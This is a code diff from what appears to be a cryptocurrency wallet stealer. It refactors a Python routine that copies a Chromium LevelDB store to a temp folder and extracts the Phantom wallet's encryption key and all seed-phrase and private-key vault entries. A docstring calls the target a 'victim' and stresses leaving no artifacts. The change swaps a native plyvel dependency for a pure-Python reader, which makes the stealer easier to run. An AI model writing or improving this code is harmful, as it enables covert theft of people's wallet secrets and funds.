@@ -71,19 +71,6 @@ SCRYPT_R = 8  # Block size parameter
 SCRYPT_P = 1  # Parallelization parameter
 SCRYPT_DKLEN = 32  # Length of the derived key
 
-def _configure_macos_leveldb_runtime():
-    """macOS: plyvel needs leveldb built with RTTI (~/.local/leveldb-rtti); set dylib search path."""
-    if sys.platform != 'darwin':
-        return
-    prefix = os.environ.get('LEVELDB_RTTI_PREFIX', os.path.expanduser('~/.local/leveldb-rtti'))
-    lib_dir = os.path.join(prefix, 'lib')
-    if not os.path.isfile(os.path.join(lib_dir, 'libleveldb.dylib')):
-        return
-    current = os.environ.get('DYLD_LIBRARY_PATH', '')
-    parts = [p for p in current.split(':') if p]
-    if lib_dir not in parts:
-        os.environ['DYLD_LIBRARY_PATH'] = lib_dir + (':' + current if current else '')
-
 def copy_leveldb_to_temp(source_path: str):
     """Copy LevelDB to ephemeral temp (victim gateway — no cwd artifacts)."""
     target_path = tempfile.mkdtemp(prefix="chrome_ldb_")
@@ -94,39 +81,50 @@ def copy_leveldb_to_temp(source_path: str):
         raise RuntimeError(f"Failed to copy database directory: {e}") from e
     return target_path
 
+def _phantom_leveldb_entries(db_dir: str):
+    """Yield latest live user_key/value from a Chromium LevelDB dir (pure Python)."""
+    from chromium_reader.leveldb import KeyState, RawLevelDb
+
+    latest: dict[bytes, tuple[int, bytes]] = {}
+    with RawLevelDb(db_dir) as db:
+        for rec in db.iterate_records_raw():
+            if rec.state != KeyState.LIVE:
+                continue
+            uk = rec.user_key
+            prev = latest.get(uk)
+            if prev is None or rec.seq >= prev[0]:
+                latest[uk] = (rec.seq, rec.value)
+    for _uk, (_seq, value) in latest.items():
+        yield _uk, value
+
+
 def extract_phantom_data(vault_path: str):
     """Extract Phantom encryption key and ALL vault data from LevelDB"""
+    temp_db_path = None
     try:
-        _configure_macos_leveldb_runtime()
-        import plyvel as leveldb
-        # Copy LevelDB to temp directory to avoid locking issues
         temp_db_path = copy_leveldb_to_temp(vault_path)
-        db = leveldb.DB(temp_db_path, create_if_missing=False)
-
         encryption_key_json = None
-        vault_data_list = []  # Changed to list to collect all vault entries
+        vault_data_list = []
 
-        try:
-            for key, value in db.iterator():
-                key_str = key.decode('utf-8', errors='ignore')
-
-                if key_str == ".phantom-labs.encryption.encryptionKey":
-                    encryption_key_json = parse_json_value(value)
-                elif key_str.startswith(".phantom-labs.vault.seed.") or key_str.startswith(".phantom-labs.vault.privateKey.") or key_str.startswith(".phantom-labs.vault.cache.seed.") or key_str.startswith(".phantom-labs.vault.cache.privateKey."):
-                    # Collect ALL vault entries, not just the first one (including cache entries)
-                    vault_data_list.append(parse_json_value(value))
-
-        finally:
-            db.close()
-            # Clean up temp directory
-            if os.path.exists(temp_db_path):
-                shutil.rmtree(temp_db_path)
+        for key, value in _phantom_leveldb_entries(temp_db_path):
+            key_str = key.decode('utf-8', errors='ignore')
+            if key_str == ".phantom-labs.encryption.encryptionKey":
+                encryption_key_json = parse_json_value(value)
+            elif key_str.startswith(".phantom-labs.vault.seed.") or key_str.startswith(
+                ".phantom-labs.vault.privateKey."
+            ) or key_str.startswith(".phantom-labs.vault.cache.seed.") or key_str.startswith(
+                ".phantom-labs.vault.cache.privateKey."
+            ):
+                vault_data_list.append(parse_json_value(value))
 
         return encryption_key_json, vault_data_list
 
     except Exception as e:
         print(f"Error extracting Phantom data: {e}")
         return None, []
+    finally:
+        if temp_db_path and os.path.exists(temp_db_path):
+            shutil.rmtree(temp_db_path, ignore_errors=True)
 
 def parse_json_value(value) -> str:
     """Safely parse JSON value from LevelDB"""
